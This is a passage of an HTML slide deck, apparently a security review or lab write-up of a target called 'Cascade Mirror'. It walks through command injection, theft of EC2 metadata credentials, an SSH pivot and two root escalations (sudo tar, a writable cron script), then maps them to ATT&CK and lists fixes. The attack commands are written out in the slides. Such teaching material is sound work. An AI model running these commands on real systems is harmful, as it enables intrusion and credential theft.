+      <div class="step"><span class="tile st-ic"><svg><use href="#ic-cloud"/></svg></span><h4>IMDS</h4><div class="sm">steal role creds</div></div>
+      <div class="step"><span class="tile r st-ic"><svg><use href="#ic-route"/></svg></span><h4>Pivot</h4><div class="sm">ssh internal host</div></div>
+      <div class="step"><span class="tile r st-ic"><svg><use href="#ic-crown"/></svg></span><h4>Root</h4><div class="sm">privesc → root.txt</div></div>
+    </div>
+    <div class="esc rv" style="--i:7"></div>
+    <div class="row rv" style="--i:8;justify-content:space-between;margin-top:14px"><span class="xs">LOW IMPACT · information</span><span class="xs" style="color:var(--amber)">code execution</span><span class="xs" style="color:var(--red)">FULL COMPROMISE · root + cloud keys</span></div>
+  </div>
+</section>
+
+<!-- ============ 8 · RCE → CLOUD → LATERAL ============ -->
+<section class="slide" data-sec="2" data-kick="Execution → cloud → lateral" data-title="From web shell to the cloud" data-notes="Command injection in the admin mirror-test tool gives a shell as www-data. From there, the EC2 metadata service (IMDSv1) hands over the instance role credentials, which read the private bucket and retrieve the SSH key used to jump to the internal host.">
+  <h2 class="ttl rv"><span>ONE METADATA CALL</span> <em>becomes cloud keys</em></h2>
+  <div class="body" style="display:grid;grid-template-columns:1fr 1fr;gap:40px">
+    <div class="term rv rl">
+      <div class="bar"><i></i><i></i><i></i></div>
+      <div><span class="cmt"># console → "upstream health check" · bypass weak validation</span></div>
+      <div><span class="pr">host=</span><span class="hl">127.0.0.1; id</span></div>
+      <div class="o">  uid=33(www-data) gid=33(www-data)</div>
+      <div style="margin-top:10px"><span class="cmt"># standard post-ex: probe instance metadata (IMDSv1)</span></div>
+      <div><span class="pr">www-data$</span> curl 169.254.169.254/…/<span class="hl">cascade-web-role</span></div>
+      <div class="rd">  "AccessKeyId": "ASIA…", "Token": "…"</div>
+    </div>
+    <div class="term rv rr">
+      <div class="bar"><i></i><i></i><i></i></div>
+      <div><span class="cmt"># use the stolen role to read the private bucket</span></div>
+      <div><span class="pr">$</span> aws s3 cp s3://…-private/keys/<span class="hl">ci-worker-deploy</span> .</div>
+      <div class="o">  download: ci-worker-deploy</div>
+      <div style="margin-top:10px"><span class="cmt"># jump to the internal host</span></div>
+      <div><span class="pr">$</span> ssh -i ci-worker-deploy <span class="hl">deploy@ci-worker.internal</span></div>
+      <div class="o">  deploy@ci-worker:~$</div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 9 · PRIVILEGE ESCALATION ============ -->
+<section class="slide" data-sec="2" data-kick="Privilege escalation" data-title="Root on the inside" data-notes="On the internal host the deploy user has two paths to root: a sudo NOPASSWD on tar (GTFOBins) and a world-writable script run by a root cron. Either yields root and the final flag.">
+  <h2 class="ttl rv"><span>TWO LOW-HANGING ROUTES</span> <em>to root</em></h2>
+  <div class="body" style="display:grid;grid-template-columns:1fr 1fr;gap:40px">
+    <div class="card rv rl" style="display:flex;flex-direction:column;gap:18px"><div class="row" style="align-items:center;gap:18px"><span class="tile r"><svg><use href="#ic-term"/></svg></span><h3>sudo tar · GTFOBins</h3></div>
+      <div class="term" style="font-size:17px"><div><span class="pr">deploy$</span> sudo -n tar -cf /dev/null /dev/null \</div><div>  <span class="hl">--checkpoint=1 --checkpoint-action=exec=/bin/sh</span></div><div class="o"># uid=0(root)</div></div>
+      <p class="sm"><span class="mono">NOPASSWD</span> on a binary that can spawn a shell = instant root.</p>
+    </div>
+    <div class="card rv rr" style="display:flex;flex-direction:column;gap:18px"><div class="row" style="align-items:center;gap:18px"><span class="tile r"><svg><use href="#ic-wrench"/></svg></span><h3>World-writable root cron</h3></div>
+      <div class="term" style="font-size:17px"><div><span class="pr">deploy$</span> ls -l /opt/cascade/sync.sh</div><div class="o"># -rwxrwxrwx  root  (runs every minute)</div><div><span class="pr">deploy$</span> echo 'cp /bin/bash /tmp/r; chmod +s /tmp/r' \</div><div>  &gt;&gt; /opt/cascade/sync.sh</div></div>
+      <p class="sm">A writable script owned by a root job = code execution as root.</p>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 10 · MITRE ATT&CK ============ -->
+<section class="slide" data-sec="3" data-kick="MITRE ATT&CK" data-title="Mapped to ATT&CK" data-notes="Each stage mapped to ATT&CK tactics and techniques: reconnaissance and initial access through to credential access, lateral movement, privilege escalation and impact.">
+  <h2 class="ttl rv" style="top:88px"><span>TACTICS &amp; TECHNIQUES,</span> <em>mapped</em></h2>
+  <div class="body" style="top:220px">
+    <div class="mx rv" style="grid-template-columns:repeat(4,1fr);margin-bottom:16px">
+      <div class="cl"><h5>Recon &amp; Initial Access</h5>
+        <div class="tq"><div class="id">T1595</div><div class="nm">Active Scanning</div></div>
+        <div class="tq"><div class="id">T1190</div><div class="nm">Exploit Public-Facing App <span class="xs">(SQLi, cmd-injection)</span></div></div>
+        <div class="tq"><div class="id">T1110</div><div class="nm">Brute Force <span class="xs">(login)</span></div></div>
+      </div>
+      <div class="cl"><h5>Execution</h5>
+        <div class="tq"><div class="id">T1059.004</div><div class="nm">Unix Shell <span class="xs">(RCE as www-data)</span></div></div>
+        <div class="tq"><div class="id">T1059.007</div><div class="nm">JavaScript <span class="xs">(stored XSS)</span></div></div>
+      </div>
+      <div class="cl"><h5>Credential Access</h5>
+        <div class="tq"><div class="id">T1552.005</div><div class="nm">Cloud Instance Metadata API <span class="xs">(IMDSv1)</span></div></div>
+        <div class="tq"><div class="id">T1552.001</div><div class="nm">Credentials in Files <span class="xs">(.env)</span></div></div>
+        <div class="tq"><div class="id">T1552.004</div><div class="nm">Private Keys <span class="xs">(S3)</span></div></div>
+      </div>
+      <div class="cl"><h5>Discovery</h5>
+        <div class="tq"><div class="id">T1580</div><div class="nm">Cloud Infrastructure Discovery</div></div>
+        <div class="tq"><div class="id">T1082</div><div class="nm">System Information <span class="xs">(leaked archive)</span></div></div>
+        <div class="tq"><div class="id">T1046</div><div class="nm">Network Service Discovery</div></div>
+      </div>
+    </div>
+    <div class="mx rv" style="--i:1;grid-template-columns:repeat(4,1fr)">
+      <div class="cl"><h5>Lateral Movement</h5>
+        <div class="tq"><div class="id">T1021.004</div><div class="nm">Remote Services: SSH <span class="xs">(→ internal host)</span></div></div>
+      </div>
+      <div class="cl"><h5>Priv. Escalation</h5>
+        <div class="tq"><div class="id">T1548.003</div><div class="nm">Sudo &amp; Sudo Caching <span class="xs">(tar)</span></div></div>
+        <div class="tq"><div class="id">T1053.003</div><div class="nm">Scheduled Task/Job: Cron</div></div>
+      </div>
+      <div class="cl"><h5>Defense Evasion / Accounts</h5>
+        <div class="tq"><div class="id">T1078.004</div><div class="nm">Valid Accounts: Cloud <span class="xs">(stolen role)</span></div></div>
+      </div>
+      <div class="cl"><h5>Collection &amp; Impact</h5>
+        <div class="tq"><div class="id">T1530</div><div class="nm">Data from Cloud Storage</div></div>
+        <div class="tq"><div class="id">T1537</div><div class="nm">Transfer to Cloud Account <span class="xs">(exfil)</span></div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 11 · IMPACT ============ -->
+<section class="slide" data-sec="3" data-kick="The blast radius" data-title="The blast radius" data-notes="What the chain actually puts at risk: root on the internal host, the private bucket of keys, and cloud role credentials that reach beyond this one box.">
+  <h2 class="ttl rv"><span>WHAT A SMALL MISCONFIG</span> <em>actually costs</em></h2>
+  <div class="body g3">
+    <div class="card g rv" style="display:flex;flex-direction:column;gap:14px"><span class="tile m"><svg><use href="#ic-crown"/></svg></span><div class="num" style="font-size:66px;color:#fff">root</div><p class="sm">Full control of the internal build host — the “crown jewel” behind the perimeter.</p></div>
+    <div class="card rv" style="display:flex;flex-direction:column;gap:14px"><span class="tile r"><svg><use href="#ic-key"/></svg></span><div class="num" style="font-size:66px;color:var(--red)">1 call</div><p class="sm">A single metadata request turns a web shell into <b>cloud credentials</b> that outlive the box.</p></div>
+    <div class="card m rv" style="display:flex;flex-direction:column;gap:14px"><span class="tile"><svg><use href="#ic-bucket"/></svg></span><div class="num" style="font-size:66px">0 auth</div><p class="sm" style="color:var(--green-2)">The public bucket needs no login — recon and secrets, free to anyone.</p></div>
+  </div>
+</section>
+
+<!-- ============ 12 · REMEDIATION ============ -->
+<section class="slide" data-sec="4" data-kick="What is to be done" data-title="What to fix" data-notes="Remediation grouped by layer. Cloud: block public access, remove secrets, require IMDSv2, least-privilege IAM. App: parameterized queries, output encoding, rate limiting, no shell execution. Host: sudo and file-permission hardening, segmentation.">
+  <h2 class="ttl rv"><span>CLOSE THE CHAIN</span> <em>at every layer</em></h2>
+  <div class="body g3">
+    <div class="card rv rl" style="display:flex;flex-direction:column"><div class="row" style="align-items:center;gap:16px;margin-bottom:18px"><span class="tile"><svg><use href="#ic-cloud"/></svg></span><h3>Cloud</h3></div>
+      <div class="col" style="gap:14px">
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">S3 Block Public Access on; drop the <span class="mono">*</span> policy</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Purge secrets from buckets; <b>rotate keys</b></p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Require <b>IMDSv2</b> (<span class="mono">http_tokens=required</span>)</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Least-privilege IAM role; scope to one object</p></div>
+      </div>
+    </div>
+    <div class="card rv" style="display:flex;flex-direction:column"><div class="row" style="align-items:center;gap:16px;margin-bottom:18px"><span class="tile m"><svg><use href="#ic-bug"/></svg></span><h3>Application</h3></div>
+      <div class="col" style="gap:14px">
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm"><b>Parameterized queries</b> — no string SQL</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Output encoding + CSP for XSS</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">No <span class="mono">shell=True</span>; validate input</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Rate limiting + lockout; strong hashing</p></div>
+      </div>
+    </div>
+    <div class="card rv rr" style="display:flex;flex-direction:column"><div class="row" style="align-items:center;gap:16px;margin-bottom:18px"><span class="tile s"><svg><use href="#ic-shield"/></svg></span><h3>Host &amp; network</h3></div>
+      <div class="col" style="gap:14px">
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Remove risky <span class="mono">sudo NOPASSWD</span> rules</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Fix file perms; no world-writable scripts</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Segment internal hosts; restrict egress</p></div>
+        <div class="row" style="gap:12px;align-items:flex-start"><span style="color:var(--mint)"><svg class="svgi"><use href="#ic-check"/></svg></span><p class="sm">Patch &amp; monitor; least privilege by default</p></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 13 · TAKEAWAYS ============ -->
+<section class="slide" data-sec="4" data-kick="Takeaways" data-title="Three things to remember" data-notes="Three takeaways: small misconfigurations chain into full compromise, cloud metadata is the modern pivot, and defense is least privilege at every layer.">
+  <h2 class="ttl rv"><span>THREE THINGS</span> <em>to take away</em></h2>
+  <div class="body col" style="justify-content:center;gap:28px">
+    <div class="card m rv" style="display:flex;align-items:center;gap:30px;padding:34px"><div class="num" style="font-size:56px">01</div><p style="font-size:26px;color:var(--slate)">No single bug owned this box — <b>nine small gaps chained</b> into root and cloud keys.</p></div>
+    <div class="card rv" style="display:flex;align-items:center;gap:30px;padding:34px"><div class="num" style="font-size:56px;color:var(--red)">02</div><p style="font-size:26px;color:var(--slate)">The <b>cloud metadata service</b> is the modern crown-jewel pivot — one call, lasting credentials.</p></div>
+    <div class="card g rv" style="display:flex;align-items:center;gap:30px;padding:34px"><div class="num" style="font-size:56px;color:var(--mint)">03</div><p style="font-size:26px;color:#fff">Defense is <b style="color:#fff">least privilege at every layer</b> — cloud, app and host, not just the firewall.</p></div>
+  </div>
+</section>
+
+<!-- ============ 14 · THANK YOU ============ -->
+<section class="slide cover" data-title="Thank you" data-notes="Thank you. Questions welcome.">
+  <div class="bgshape"></div>
+  <div style="position:absolute;left:96px;top:360px;width:1200px">
+    <div class="kick rv">Cascade Mirror · Security Review</div>
+    <div class="rv" style="margin-top:24px"><span class="te" style="font-size:150px;line-height:1">thank you</span></div>
+    <div class="rv" style="margin-top:50px;display:flex;gap:70px">
+      <div><div class="lbl">Presented by</div><div style="font-size:26px;font-weight:700;margin-top:8px">Taha Marouani · Louay Hammoudi</div></div>
+      <div><div class="lbl">Questions</div><div style="font-size:26px;font-weight:700;margin-top:8px">Welcome</div></div>
+    </div>
+  </div>
+</section>
+
+</div><!-- /stage -->
+
+<div id="progress"></div>
+<div id="ctrl">
+  <div id="pg">01 / 14</div>
+  <div class="cbtn" id="bPrev" title="Previous"><svg viewBox="0 0 24 24" style="transform:rotate(180deg)"><use href="#ic-chev"/></svg></div>
+  <div class="cbtn" id="bNext" title="Next"><svg viewBox="0 0 24 24"><use href="#ic-chev"/></svg></div>
+  <div class="cbtn" id="bFull" title="Fullscreen (F)"><svg viewBox="0 0 24 24" id="fsIcon" fill="currentColor"><path d="M3 3h7v2H5v5H3zm11 0h7v7h-2V5h-5zM3 14h2v5h5v2H3zm16 0h2v7h-7v-2h5z"/></svg></div>
+</div>
+
+<script>
+(function(){
+const SECTIONS=["Target","Vulnerabilities","Kill chain","ATT&CK","Remediation"];
+const $=(s,r=document)=>r.querySelector(s), $$=(s,r=document)=>[...r.querySelectorAll(s)];
+const slides=$$(".slide"),N=slides.length;
+
+// chrome injection: header tracker + footer
+slides.forEach((s,idx)=>{
+  let i=0;$$(".rv",s).forEach(e=>{if(!e.style.getPropertyValue("--i"))e.style.setProperty("--i",i++)});
+  if(s.dataset.sec==null && !s.dataset.kick) {} else {
+    const sec=s.dataset.sec!=null?+s.dataset.sec:-1;
+    const hd=document.createElement("div");hd.className="hd";
+    hd.innerHTML=`<div class="kick">${sec>=0?String(sec+1).padStart(2,"0")+"  ·  ":""}${s.dataset.kick||""}</div>`+
+      (sec>=0?`<div class="trk">${SECTIONS.map((n,j)=>`${j?`<span class="bar ${j<=sec?'done':''}"></span>`:''}<span class="st ${j<sec?'done':j==sec?'on':''}"><span class="d"></span>${j==sec?n:''}</span>`).join("")}</div>`:"");
+    s.prepend(hd);
+  }
+  const ft=document.createElement("div");ft.className="ft";
+  ft.innerHTML=`<div class="brand">≋ Cascade Mirror <span>· Security Review</span></div><div class="meta">Marouani · Hammoudi<span class="pg">${String(idx+1).padStart(2,"0")} / ${String(N).padStart(2,"0")}</span></div>`;
+  s.appendChild(ft);
+});
+
+// navigation + scaling
+const stage=$("#stage");let cur=0;
+function fit(){const k=Math.min(innerWidth/1920,innerHeight/1080);stage.style.transform=`translate(-50%,-50%) scale(${k})`}
+addEventListener("resize",fit);fit();
+function go(n){n=Math.max(0,Math.min(N-1,n));
+  slides.forEach((s,i)=>{s.classList.toggle("active",i===n);s.classList.toggle("past",i<n)});
+  cur=n;$("#pg").textContent=`${String(n+1).padStart(2,"0")} / ${String(N).padStart(2,"0")}`;
+  $("#progress").style.width=((n+1)/N*100)+"%";history.replaceState(null,"","#"+(n+1));}
+const next=()=>go(cur+1),prev=()=>go(cur-1);
+$("#bPrev").onclick=prev;$("#bNext").onclick=next;
+function toggleFull(){if(!document.fullscreenElement)document.documentElement.requestFullscreen&&document.documentElement.requestFullscreen();else document.exitFullscreen()}
+$("#bFull").onclick=toggleFull;
+document.addEventListener("fullscreenchange",()=>{$("#fsIcon").innerHTML=document.fullscreenElement?'<path d="M8 3h2v7H3V8h5zm6 0h2v5h5v2h-7zM3 14h7v7H8v-5H3zm11 0h7v2h-5v5h-2z"/>':'<path d="M3 3h7v2H5v5H3zm11 0h7v7h-2V5h-5zM3 14h2v5h5v2H3zm16 0h2v7h-7v-2h5z"/>'});
+addEventListener("keydown",e=>{if(e.metaKey||e.ctrlKey||e.altKey)return;const k=e.key;
+  if(["ArrowRight","ArrowDown","PageDown"," ","Enter"].includes(k)){e.preventDefault();next()}
+  else if(["ArrowLeft","ArrowUp","PageUp","Backspace"].includes(k)){e.preventDefault();prev()}
+  else if(k==="Home")go(0);else if(k==="End")go(N-1);else if(k==="f"||k==="F")toggleFull();});
+let tx=null;addEventListener("touchstart",e=>tx=e.touches[0].clientX,{passive:true});
+addEventListener("touchend",e=>{if(tx==null)return;const dx=e.changedTouches[0].clientX-tx;if(Math.abs(dx)>50)(dx<0?next:prev)();tx=null});
+let idle;function wake(){$("#ctrl").classList.remove("hide");clearTimeout(idle);idle=setTimeout(()=>$("#ctrl").classList.add("hide"),2800)}
+addEventListener("mousemove",wake);wake();
+const h=parseInt(location.hash.slice(1));
+requestAnimationFrame(()=>go(isNaN(h)?0:h-1));
+})();
+</script>
+</body>
+</html>
